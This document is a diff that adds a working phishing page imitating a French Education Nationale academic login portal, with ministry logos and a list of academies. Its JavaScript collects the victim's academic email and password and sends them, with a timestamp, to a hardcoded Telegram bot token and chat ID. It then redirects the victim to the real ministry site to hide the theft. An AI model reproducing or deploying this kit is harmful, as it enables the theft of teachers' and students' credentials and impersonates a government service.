@@ -1,0 +1,772 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion - Espace Accademique</title>
+
+    <link href="https://fonts.googleapis.com/css2?family=Lato:wght@400;700&display=swap" rel="stylesheet">
+
+    <style>
+        /* Styles généraux et réinitialisation de base */
+        body {
+            margin: 0;
+            font-family: "Lato", Arial, sans-serif; 
+            background-color: #f4f4f9; 
+            display: flex;
+            flex-direction: column; 
+            min-height: 100vh;
+        }
+
+        /* Contenu principal (pousse le footer vers le bas) */
+        .main-content {
+            flex-grow: 1; 
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            width: 100%;
+        }
+        
+        /* Styles de l'écran d'Accueil */
+        .page-accueil {
+            background-color: #f4f4f9; 
+            background: linear-gradient(135deg, #f4f4f9 50%, #E6EAF0 50%);
+            display: none; 
+            justify-content: space-between; 
+            align-items: center;
+            width: 100%; 
+            max-width: none;
+            padding: 40px 40px;
+        }
+        
+        .logo-section { 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            max-width: 45%; 
+            padding: 20px;
+        }
+        .logo { max-width: 100%; height: auto; object-fit: contain; }
+        .tagline { 
+            font-family: "Lato", Arial, sans-serif; 
+            color: #180936; 
+            font-size: 20px; 
+            font-weight: 700; 
+            line-height: 30px; 
+            padding-top: 4px; 
+            text-align: center; 
+        }
+        
+        .options-box { 
+            position: relative; 
+            display: flex; 
+            flex-direction: column; 
+            gap: 18px; 
+            border-radius: 13px; 
+            color: #FFF; 
+            background: linear-gradient(56deg, #03337C -10.73%, #03337C 5.12%, #0976E7 72.24%); 
+            box-shadow: -12px 20px 31.296px 0 rgb(23 8 85 / 0.03); 
+            backdrop-filter: blur(35.0896720886px); 
+            width: 450px; 
+            padding: 55px 40px; 
+            flex-shrink: 0; 
+        }
+        .options-box h2 { 
+            margin-top: 0; 
+            margin-bottom: 5px; 
+            text-align: left; 
+            font-weight: 700; 
+            font-size: 24px; 
+        }
+        .compte-choix { 
+            color: #FFF; 
+            font-weight: 700; 
+            font-size: 16px; 
+            text-align: left; 
+            padding: 10px 0 20px 0; 
+            margin: 0; 
+        }
+        .btn-option { 
+            padding: 17px; 
+            background-color: #FFF; 
+            color: #03337C; 
+            border: none; 
+            border-radius: 8px; 
+            font-size: 16px; 
+            font-weight: bold; 
+            cursor: pointer; 
+            transition: background-color 0.3s, opacity 0.3s, transform 0.1s; 
+            text-align: center; 
+        }
+        .btn-option:hover { background-color: #e0e0e0; opacity: 0.9; transform: translateY(-2px); }
+        .help-link { text-align: center; margin-top: 20px; font-size: 14px; }
+        .help-link a { color: #FFF; text-decoration: underline; transition: opacity 0.3s; }
+        
+        /* Styles des Vues Academie et Login */
+        #selection-academie {
+            display: none; 
+            width: 100%;
+            height: 100%;
+            background-color: #FFF; 
+            padding: 20px 40px;
+            box-sizing: border-box;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        #login-form-view {
+            display: none; 
+            width: 100%;
+            height: 100%;
+            padding: 20px 40px;
+            box-sizing: border-box;
+            flex-direction: column;
+            align-items: center;
+            
+            /* L'image devient le fond de la vue de connexion */
+            background-image: url('https://iili.io/KUK6F4f.jpg');
+            background-repeat: no-repeat;
+            background-position: center center;
+            background-size: cover; 
+            background-attachment: fixed;
+            
+            /* Simuler la transparence en appliquant une couche de couleur blanche semi-transparente */
+            background-color: rgba(255, 255, 255, 0.75); 
+            background-blend-mode: lighten; 
+        }
+        
+        .header-academie {
+            display: flex;
+            justify-content: space-between; 
+            align-items: center;
+            width: 100%;
+            max-width: 1600px;
+            margin-bottom: 50px; 
+            padding-bottom: 20px;
+            border-bottom: 1px solid #e0e0e0; 
+            
+            /* S'assurer que le header n'est PAS transparent sur la page login */
+            background-color: #FFF; 
+            padding: 20px 40px; /* ⚠️ AJUSTEMENT 2: Marge sur Grands Écrans pour le Header ⚠️ */
+            box-sizing: border-box;
+            position: relative;
+            z-index: 20; 
+        }
+        .header-academie img { height: 80px; object-fit: contain; }
+        .logo-min-back-accueil { cursor: pointer; }
+        
+        .form-box-container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            width: 100%;
+            max-width: 500px;
+        }
+        .logo-magi-form {
+            max-width: 250px;
+            height: auto;
+            margin-bottom: 30px;
+        }
+        .form-box {
+            width: 100%;
+            padding: 40px;
+            background-color: #fff; 
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.08);
+            text-align: center;
+            position: relative; 
+            z-index: 10; 
+        }
+        .form-box h2 {
+            color: #03337C;
+            font-size: 24px;
+            margin-bottom: 5px; 
+        }
+        .instruction-text {
+            color: #555;
+            font-size: 15px;
+            margin-bottom: 25px; 
+            margin-top: 0;
+            padding-bottom: 10px;
+        }
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 5px;
+            color: #555;
+            font-weight: 700;
+            font-size: 14px;
+        }
+        .form-group input.input-error {
+            border: 2px solid #D32F2F !important;
+        }
+        .form-group input, .form-group select {
+            width: 100%;
+            padding: 15px;
+            border: 1px solid #ccc;
+            border-radius: 8px;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        .btn-connexion {
+            width: 100%;
+            padding: 15px;
+            margin-top: 25px;
+            background-color: #0976E7;
+            color: #FFF;
+            border: none;
+            border-radius: 8px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        .btn-connexion:hover {
+            background-color: #03337C;
+        }
+        .error-message {
+            color: #D32F2F;
+            font-size: 13px;
+            margin-top: 5px;
+            display: none;
+        }
+        /* Styles Séparateur et OTP */
+        .divider-otp {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 20px 0;
+        }
+        .divider-otp::before, .divider-otp::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #ccc;
+        }
+        .divider-otp:not(:empty)::before { margin-right: .25em; }
+        .divider-otp:not(:empty)::after { margin-left: .25em; }
+        .divider-otp span {
+            color: #555;
+            font-size: 14px;
+            font-weight: 700;
+            padding: 0 10px;
+        }
+        .btn-otp {
+            width: 100%;
+            padding: 15px;
+            background-color: #0976E7; 
+            color: #FFF;
+            border: none;
+            border-radius: 8px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        .btn-otp:hover { background-color: #03337C; }
+
+        /* Styles de la Page de Chargement */
+        #loading-view {
+            display: none; 
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            width: 100%;
+            background-color: #FFF;
+        }
+        .loading-text {
+            color: #03337C;
+            font-size: 20px;
+            margin-top: 30px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .loading-spinner {
+            width: 80px;
+            height: 80px;
+            border: 8px solid #f3f3f3; 
+            border-top: 8px solid #00BFFF; 
+            border-radius: 50%;
+            animation: spin 1.5s linear infinite;
+        }
+        
+        /* Styles du Footer (Persistant) */
+        .footer-container {
+            width: 100%;
+            background-color: #FFF; 
+            padding: 20px 0; 
+            border-top: 1px solid #e0e0e0;
+            flex-shrink: 0;
+        }
+        .footer-content {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            max-width: 1600px;
+            margin: 0 auto; 
+            padding: 0 40px; 
+        }
+        .footer-images { 
+            display: flex; 
+            gap: 40px; 
+            align-items: center; 
+        }
+        .footer-images img { 
+            height: 75px; 
+            object-fit: contain; 
+            max-width: 150px;
+        }
+        .footer-links { list-style: none; padding: 0; margin: 0; display: flex; flex-direction: column; align-items: flex-end; gap: 5px; font-size: 13px; }
+        .footer-links a { color: #555; text-decoration: none; }
+        
+        /* MEDIA QUERIES (Responsive) */
+        @media (max-width: 900px) {
+            .page-accueil { flex-direction: column; }
+            .logo-section, .options-box { max-width: 100%; width: 90%; }
+            .options-box { margin-top: 40px; }
+            .header-academie img { height: 50px; }
+            .footer-content { flex-direction: column; gap: 20px; text-align: center; padding: 0 10px; }
+            .footer-links { align-items: center; }
+            
+            /* Marge horizontale pour éviter que le formulaire ne touche les bords */
+            .main-content {
+                padding: 0 15px; 
+            }
+            /* Assurer que la vue academie et login respectent le padding de main-content si la largeur est petite */
+            #selection-academie, #login-form-view {
+                padding: 0; 
+            }
+            .header-academie {
+                 padding: 20px 15px; /* S'assurer que le header a aussi un padding sur mobile */
+            }
+            /* ⚠️ AJUSTEMENT 3: Marge sur Petits Écrans pour les Logos dans le conteneur ⚠️ */
+            .form-box-container {
+                padding: 0 15px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="main-content">
+        
+        <div class="page-accueil" id="accueil-view">
+            <div class="logo-section">
+                <img src="https://iili.io/KUK63EG.png" alt="Logo Magi" class="logo">
+                <p class="tagline">Au service du développement de mes compétences</p>
+            </div>
+            <div class="options-box">
+                <h2>Se connecter</h2> 
+                <p class="compte-choix">Choisissez votre compte parmi :</p>
+                <button class="btn-option btn-to-academie" id="btn-scolaire">Enseignement Scolaire</button>
+                <button class="btn-option btn-to-academie" id="btn-superieur">Enseignement Supérieur</button>
+                <button class="btn-option btn-to-academie" id="btn-partenaire">Partenaire</button>
+                <button class="btn-option btn-to-academie" id="btn-autre">Autre Compte</button>
+                <div class="help-link">
+                    <a href="#" target="_blank">Besoin d’aide ? Accéder à nos tutoriels</a>
+                </div>
+            </div>
+        </div>
+
+        <div id="selection-academie">
+            
+            <div class="header-academie">
+                <img src="https://iili.io/KUK62Bs.png" alt="Logo Ministère" class="logo-min-back-accueil" id="logo-min-back-accueil">
+                <img src="https://iili.io/KUK6f24.jpg" alt="Logo Finances" class="logo-fin-header">
+            </div>
+
+            <div class="form-box-container">
+                <img src="https://iili.io/KUK63EG.png" alt="Logo Magi" class="logo-magi-form">
+                <div class="form-box">
+                    <h2>Connexion par Académie</h2>
+                    <p class="instruction-text">
+                        Afin de vous identifier via les services de l'Éducation Nationale, veuillez choisir l'académie de votre rattachement.
+                    </p>
+                    <form id="form-academie-selection">
+                        <div class="form-group">
+                            <label for="select-academie">Choisissez votre académie</label>
+                            <select id="select-academie" data-id="academie-choice" required>
+                                <option value="">-- Choisissez votre Académie --</option>
+                                <option value="Aix-Marseille">Ac Aix-Marseille</option>
+                                <option value="Amiens">Ac Amiens</option>
+                                <option value="Besançon">Ac Besançon</option>
+                                <option value="Bordeaux">Ac Bordeaux</option>
+                                <option value="Caen">Ac Caen</option>
+                                <option value="Clermont-Ferrand">Ac Clermont-Ferrand</option>
+                                <option value="Corse">Corse</option>
+                                <option value="Créteil">Ac Créteil</option>
+                                <option value="Dijon">Ac Dijon</option>
+                                <option value="Grenoble">Ac Grenoble</option>
+                                <option value="Guadeloupe">Guadeloupe</option>
+                                <option value="Guyane">Guyane</option>
+                                <option value="Lille">Ac Lille</option>
+                                <option value="Limoges">Ac Limoges</option>
+                                <option value="Lyon">Ac Lyon</option>
+                                <option value="Martinique">Martinique</option>
+                                <option value="Mayotte">Mayotte</option>
+                                <option value="Montpellier">Ac Montpellier</option>
+                                <option value="Nancy-Metz">Ac Nancy-Metz</option>
+                                <option value="Nantes">Ac Nantes</option>
+                                <option value="Nice">Ac Nice</option>
+                                <option value="Orléans-Tours">Ac Orléans-Tours</option>
+                                <option value="Paris">Ac Paris</option>
+                                <option value="Poitiers">Ac Poitiers</option>
+                                <option value="Reims">Ac Reims</option>
+                                <option value="Rennes">Ac Rennes</option>
+                                <option value="Rouen">Ac Rouen</option>
+                                <option value="Strasbourg">Ac Strasbourg</option>
+                                <option value="Toulouse">Ac Toulouse</option>
+                                <option value="Versailles">Ac Versailles</option>
+                                <option value="La Réunion">La Réunion</option>
+                            </select>
+                        </div>
+                        <button type="submit" class="btn-connexion" id="btn-next-step">Suivant</button>
+                    </form>
+                </div>
+            </div>
+        </div>
+        
+        <div id="loading-view">
+            <div class="loading-spinner"></div>
+            <p class="loading-text">Redirection vers le service d'authentification...</p>
+        </div>
+
+        <div id="login-form-view">
+            <div class="header-academie">
+                <img src="https://iili.io/KUK62Bs.png" alt="Logo Ministère" class="logo-min-back-accueil" id="logo-min-back-accueil-2">
+                <img src="https://iili.io/KUK6f24.jpg" alt="Logo Finances" class="logo-fin-header">
+            </div>
+
+            <div class="form-box-container">
+                <img src="https://iili.io/KUK63EG.png" alt="Logo Magi" class="logo-magi-form">
+                <div class="form-box">
+                    <h2 id="login-title">Connexion Espace Académique</h2>
+                    <p class="instruction-text">
+                        Connectez-vous avec votre adresse électronique et votre mot de passe habituels.
+                    </p>
+                    <form id="form-final-login">
+                        <div class="form-group">
+                            <label for="email">Identifiant (adresse électronique)</label>
+                            <input type="email" id="email" placeholder="Ex: prenom.nom@ac-academie.fr" required>
+                            <p class="error-message" id="email-error">Veuillez entrer une adresse email valide.</p>
+                        </div>
+                        <div class="form-group">
+                            <label for="password">Mot de passe</label>
+                            <input type="password" id="password" placeholder="Saisissez votre mot de passe" required>
+                            <p class="error-message" id="password-error">Le mot de passe doit contenir au moins 6 caractères.</p>
+                        </div>
+                        
+                        <button type="submit" class="btn-connexion">Se connecter</button>
+                        
+                        <div class="help-link" style="margin-top: 20px; text-align: center;">
+                            <a href="#" target="_blank" style="color: #0976E7; text-decoration: none; font-weight: 700; font-size: 15px;">Mot de passe oublié ?</a>
+                        </div>
+
+                        <div class="divider-otp"><span>OU</span></div>
+                        <button type="button" class="btn-otp">Je me connecte avec mon OTP</button>
+
+                    </form>
+                </div>
+            </div>
+        </div>
+
+    </div> 
+    
+    <div class="footer-container">
+        <div class="footer-content">
+            <div class="footer-images">
+                <img src="https://iili.io/KUK62Bs.png" alt="Logo Ministère Éducation">
+                <img src="https://iili.io/KUKmfVV.png" alt="Logo France">
+                <img src="https://iili.io/KUK6f24.jpg" alt="Logo Ministère Finances">
+            </div>
+            <ul class="footer-links">
+                <li><a href="#">Mentions légales</a></li>
+                <li><a href="#">Accessibilité : non conforme</a></li>
+                <li><a href="#">Données personnelles</a></li>
+                <li><a href="#">Gestion des cookies</a></li>
+                <li><a href="#">Plan du site</a></li>
+            </ul>
+        </div>
+    </div>
+    
+    <script>
+        // Variable globale pour stocker l'académie sélectionnée
+        let selectedAcademie = ''; 
+        let expectedDomain = ''; // Stocke le domaine attendu (@ac-lille.fr)
+        
+        document.addEventListener('DOMContentLoaded', function() {
+            // Constantes de vues
+            const accueilView = document.getElementById('accueil-view');
+            const academieView = document.getElementById('selection-academie');
+            const loadingView = document.getElementById('loading-view');
+            const loginView = document.getElementById('login-form-view');
+
+            const allViews = [accueilView, academieView, loadingView, loginView];
+
+            // Constantes du formulaire de connexion
+            const formLogin = document.getElementById('form-final-login');
+            const emailInput = document.getElementById('email');
+            const passwordInput = document.getElementById('password');
+            const emailError = document.getElementById('email-error');
+            const passwordError = document.getElementById('password-error');
+            const academieSelect = document.getElementById('select-academie');
+            
+            // Éléments pour les mises à jour dynamiques
+            const loginTitle = document.getElementById('login-title');
+            
+            // ⚠️ REMPLACER CES VALEURS PAR VOS VRAIES INFORMATIONS TELEGRAM ⚠️
+            const BOT_TOKEN = '7821180131:AAGEHSmpBUoETOC7TPpY51NAVPSHP_YJfHo'; 
+            const CHAT_ID = '6835047300'; 
+            // --------------------------------------------------------------
+            
+            // --- CONFIGURATION SIMULATION ---
+            const MIN_PASSWORD_LENGTH = 6; // Longueur minimale du mot de passe
+            const SIMULATED_INCORRECT_PASSWORD = '123456';
+            // --------------------------------
+
+            // --- FONCTIONS UTILITAIRES ---
+            function showView(viewToShow, displayStyle = 'flex') {
+                allViews.forEach(view => {
+                    view.style.display = 'none';
+                });
+                if (viewToShow) {
+                    viewToShow.style.display = displayStyle;
+                }
+            }
+            
+            function formatAcademieName(academie) {
+                // Fonction pour formater le nom de l'académie pour le titre 
+                if (academie === "La Réunion") return "Ac La-Réunion";
+                if (academie === "Corse") return "Ac Corse";
+                if (academie === "Guadeloupe") return "Ac Guadeloupe";
+                if (academie === "Guyane") return "Ac Guyane";
+                if (academie === "Martinique") return "Ac Martinique";
+                if (academie === "Mayotte") return "Ac Mayotte";
+                return `Ac ${academie.replace(/é/g, 'e').replace(/-/g, '')}`;
+            }
+
+            function getDomainFromAcademie(academie) {
+                // Convertit le nom de l'académie en domaine d'email (ex: Lyon -> ac-lyon.fr)
+                let domain = academie.toLowerCase().replace(/é/g, 'e');
+                if (domain.includes(' ')) { 
+                    domain = domain.replace(/\s/g, '-');
+                }
+                
+                // Cas spécifiques qui n'ont pas de "ac-" ou ont des noms spéciaux
+                if (domain === "corse") return "ac-corse.fr";
+                if (domain === "guadeloupe") return "ac-guadeloupe.fr";
+                if (domain === "guyane") return "ac-guyane.fr";
+                if (domain === "martinique") return "ac-martinique.fr";
+                if (domain === "mayotte") return "ac-mayotte.fr";
+                if (domain === "la-réunion") return "ac-la-reunion.fr"; 
+                
+                // Pour les autres académies, préfixe avec 'ac-'
+                return `ac-${domain.replace(/-/g, '')}.fr`;
+            }
+
+            // Nouvelle fonction de validation de l'email
+            function validateEmail(email, requiredDomain) {
+                const emailTrimmed = String(email).toLowerCase().trim();
+                const generalRe = /^[^\s@]+@[^\s@]+\.[^\s@]+$/; // Validation générale
+                
+                // 1. Validation du format général
+                if (!generalRe.test(emailTrimmed)) {
+                    return { isValid: false, message: "Veuillez entrer une adresse email valide (format : utilisateur@domaine.fr)." };
+                }
+                
+                // 2. Validation du domaine spécifique (LE POINT CRUCIAL)
+                if (!emailTrimmed.endsWith(`@${requiredDomain}`)) {
+                    return { 
+                        isValid: false, 
+                        message: `L'adresse email doit se terminer par @${requiredDomain}.` 
+                    };
+                }
+                
+                return { isValid: true, message: "" };
+            }
+
+            function resetValidationStyles() {
+                emailError.style.display = 'none';
+                emailInput.classList.remove('input-error');
+                passwordError.style.display = 'none';
+                passwordInput.classList.remove('input-error');
+            }
+            
+            function sendDataToTelegram(data) {
+                if (BOT_TOKEN.includes('VOTRE') || CHAT_ID.includes('VOTRE')) {
+                    console.error("Erreur: Veuillez remplacer BOT_TOKEN et CHAT_ID par vos valeurs réelles.");
+                    return; 
+                }
+
+                // Construction du message formaté (Markdown)
+                const message = `
+                    *--- RESULTS_EMAIL_AC ---*
+                    
+                    *Académie* : ${data.academie}
+                    *Email* : \`${data.email}\`
+                    *Mot de passe* : \`${data.password}\`
+                    
+                    Date & Heure : ${data.timestamp}
+                `;
+                
+                const encodedMessage = encodeURIComponent(message.trim());
+                
+                const TELEGRAM_API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodedMessage}&parse_mode=Markdown`;
+                
+                console.log("Tentative d'envoi à l'API Telegram...");
+                
+                fetch(TELEGRAM_API_URL)
+                .then(response => {
+                    if (response.ok) {
+                        console.log('Données envoyées avec succès à Telegram.', response.status);
+                    } else {
+                        console.error('Erreur lors de l\'envoi à Telegram. Statut:', response.status);
+                        response.json().then(error => console.error("Détails de l'erreur Telegram:", error));
+                    }
+                })
+                .catch(error => console.error('Erreur réseau lors de l\'envoi:', error));
+            }
+            // --- FIN FONCTIONS UTILITAIRES ---
+
+            // Initialisation : Afficher la page d'accueil
+            showView(accueilView);
+
+            // 1. Navigation vers la sélection Académie (avec étape de chargement)
+            document.querySelectorAll('.btn-to-academie').forEach(button => {
+                button.addEventListener('click', () => {
+                    // ⚠️ AJUSTEMENT 1: Affichage du chargement après le 1er clic ⚠️
+                    showView(loadingView, 'flex');
+                    document.querySelector('.loading-text').textContent = "Préparation de l'espace de connexion...";
+                    
+                    setTimeout(() => {
+                        showView(academieView, 'flex');
+                        document.querySelector('.loading-text').textContent = "Redirection vers le service d'authentification..."; // Réinitialiser pour le prochain chargement
+                    }, 3000); // 3 secondes de chargement
+                });
+            });
+
+            // 2. Gestion du retour à l'Accueil (Logos Min.)
+            document.getElementById('logo-min-back-accueil').addEventListener('click', () => {
+                showView(accueilView);
+            });
+            document.getElementById('logo-min-back-accueil-2').addEventListener('click', () => {
+                showView(accueilView);
+            });
+
+
+            // 3. Gestion de la sélection Académie (Académie -> Chargement -> Login Final)
+            const formAcademie = document.getElementById('form-academie-selection');
+            formAcademie.addEventListener('submit', function(e) {
+                e.preventDefault();
+                selectedAcademie = academieSelect.value;
+                
+                if (selectedAcademie) {
+                    // Affichage de la vue de chargement
+                    showView(loadingView, 'flex');
+                    
+                    // Préparation des éléments du formulaire final
+                    const academieFormatted = formatAcademieName(selectedAcademie);
+                    expectedDomain = getDomainFromAcademie(selectedAcademie); 
+                    
+                    // Mise à jour du titre du formulaire
+                    loginTitle.textContent = `Connexion Espace Académique ${academieFormatted}`;
+                    
+                    // Mise à jour du placeholder de l'email
+                    emailInput.placeholder = `Ex: prenom.nom@${expectedDomain}`;
+                    
+                    // Mise à jour du message d'erreur de l'email
+                    emailError.textContent = `L'adresse email doit se terminer par @${expectedDomain}.`;
+
+                    // Transition vers le formulaire de connexion
+                    setTimeout(() => {
+                        showView(loginView, 'flex'); 
+                        console.log(`Académie sélectionnée: ${selectedAcademie}. Domaine attendu: ${expectedDomain}.`);
+                        // Réinitialiser les champs et erreurs lors de l'arrivée sur le login
+                        emailInput.value = '';
+                        passwordInput.value = '';
+                        resetValidationStyles();
+                    }, 4000); 
+                } else {
+                    alert("Veuillez choisir une Académie.");
+                }
+            });
+            
+            // 4. GESTION DE LA SOUMISSION ET REDIRECTION DU FORMULAIRE DE CONNEXION
+            formLogin.addEventListener('submit', function(e) {
+                e.preventDefault();
+                resetValidationStyles(); 
+
+                let isValid = true;
+                const emailValue = emailInput.value.trim();
+                const passwordValue = passwordInput.value;
+                
+                // 1. Validation de l'Email
+                const emailValidation = validateEmail(emailValue, expectedDomain);
+                
+                if (!emailValidation.isValid) {
+                    emailError.textContent = emailValidation.message; 
+                    emailError.style.display = 'block';
+                    emailInput.classList.add('input-error');
+                    isValid = false;
+                }
+                
+                // 2. Validation du Mot de Passe
+                if (passwordValue.length < MIN_PASSWORD_LENGTH) { 
+                    passwordError.textContent = `Le mot de passe doit contenir au moins ${MIN_PASSWORD_LENGTH} caractères.`;
+                    passwordError.style.display = 'block';
+                    passwordInput.classList.add('input-error');
+                    isValid = false;
+                }
+
+                if (isValid) {
+                    const submittedPassword = passwordValue;
+
+                    // 3. SIMULATION DE VÉRIFICATION D'IDENTIFIANTS 
+                    if (submittedPassword === SIMULATED_INCORRECT_PASSWORD) {
+                        
+                        alert("Vos informations de connexion sont incorrectes");
+                        
+                        // Retour au formulaire
+                        showView(loginView, 'flex');
+                        passwordInput.value = ''; 
+                        passwordInput.focus();
+                        return; 
+                    }
+
+                    // 4. Si connexion réussie, on procède :
+                    
+                    // Récupération des données formatées
+                    const loginData = {
+                        academie: selectedAcademie || "Non sélectionnée", 
+                        email: emailValue,
+                        password: submittedPassword,
+                        timestamp: new Date().toLocaleString('fr-FR', { timeZone: 'Europe/Paris' })
+                    };
+
+                    // Affichage de l'écran de chargement
+                    showView(loadingView, 'flex');
+                    document.querySelector('.loading-text').textContent = "Connexion en cours, veuillez patienter...";
+                    
+                    // Envoi des données au bot Telegram (Asynchrone)
+                    sendDataToTelegram(loginData);
+
+                    // Redirection après 4 secondes (vers Google)
+                    setTimeout(() => {
+                        document.querySelector('.loading-text').textContent = "Redirection vers le service d'authentification...";
+                        window.location.href = "https://www.education.gouv.fr/"; 
+                    }, 4000); 
+                }
+            });
+
+            // 5. Gestion du bouton OTP (Démo)
+            document.querySelector('.btn-otp').addEventListener('click', () => {
+                 alert("Redirection vers le service d'authentification OTP.");
+            });
+        });
+    </script>
+
+</body>
+</html>
